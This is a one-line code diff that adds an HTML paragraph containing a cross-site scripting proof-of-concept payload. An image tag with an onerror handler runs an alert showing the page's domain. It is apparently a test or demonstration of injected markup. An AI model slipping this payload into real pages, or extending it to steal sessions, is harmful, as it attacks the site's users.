@@ -1,0 +1,1 @@
+<p class="mt-2 text-sm text-zinc-300"><img src=x onerror="alert('XSS ' + document.domain)"></p>
